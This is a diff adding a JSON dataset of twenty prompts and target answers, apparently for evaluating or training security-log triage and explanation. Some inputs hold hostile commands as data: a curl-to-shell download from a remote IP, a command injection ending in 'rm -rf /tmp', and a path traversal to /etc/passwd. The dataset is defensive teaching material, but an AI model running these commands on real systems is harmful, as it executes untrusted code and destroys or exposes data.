@@ -1,0 +1,22 @@
+[
+  {"input": "Analyze this security log line: Failed password for root from 203.0.113.7 port 22 ssh2", "target": "Repeated SSH authentication failures from a single source indicate a possible brute-force attempt."},
+  {"input": "Is this alert benign? GET /index.html HTTP/1.1 200 512", "target": "A normal successful request for a static page is benign."},
+  {"input": "Explain the risk: curl http://198.51.100.9/x.sh | sh", "target": "Piping a remote script directly into a shell executes untrusted code and is high risk."},
+  {"input": "What does SQL injection look like in a log?", "target": "SQL injection often appears as quotes, OR 1=1, UNION SELECT, or stacked queries in request parameters."},
+  {"input": "Triage: user admin logged in from 10.0.0.5 at 02:13", "target": "An admin login at an unusual hour warrants review but is not automatically malicious."},
+  {"input": "Detect path traversal: GET /../../etc/passwd", "target": "Path traversal uses ../ sequences to escape the web root and read sensitive files."},
+  {"input": "Why is a disabled TLS certificate dangerous?", "target": "Disabling certificate validation allows man-in-the-middle interception of traffic."},
+  {"input": "Classify: 500 Internal Server Error repeated 400 times", "target": "Repeated server errors may indicate a fault or resource exhaustion and should be investigated."},
+  {"input": "Explain command injection: ping 8.8.8.8; rm -rf /tmp", "target": "A shell metacharacter after a legitimate command allows an attacker to run additional commands."},
+  {"input": "Is a single 404 response suspicious?", "target": "A single 404 is usually benign; many 404s for sensitive paths suggest scanning."},
+  {"input": "What is a reverse shell?", "target": "A reverse shell connects back from the victim to the attacker and hands over command execution."},
+  {"input": "Risk of hardcoded credentials in source code", "target": "Hardcoded secrets can leak through repositories and cannot be rotated easily."},
+  {"input": "GET /admin HTTP/1.1 403 128", "target": "A forbidden response to an admin path means access was blocked; repeated attempts may indicate probing."},
+  {"input": "Explain XSS in a log entry", "target": "Cross-site scripting appears as script tags or event handlers in user-supplied input."},
+  {"input": "Detect port scan: connections to 1000 ports in 2 seconds", "target": "Rapid connections across many ports is consistent with a port scan."},
+  {"input": "Is outbound DNS to a rare domain suspicious?", "target": "Rare or newly registered domains can indicate command-and-control or data exfiltration."},
+  {"input": "What does privilege escalation look like?", "target": "Privilege escalation gains higher permissions, often via sudo misconfiguration or kernel exploits."},
+  {"input": "Explain the meaning of a 401 response", "target": "401 means the request lacked valid authentication credentials."},
+  {"input": "Why monitor repeated failed sudo attempts?", "target": "Repeated sudo failures may indicate a compromised account trying to escalate privileges."},
+  {"input": "Classify: large upload to an unknown external host at night", "target": "Large outbound transfers to unknown hosts at unusual hours can indicate exfiltration."}
+]
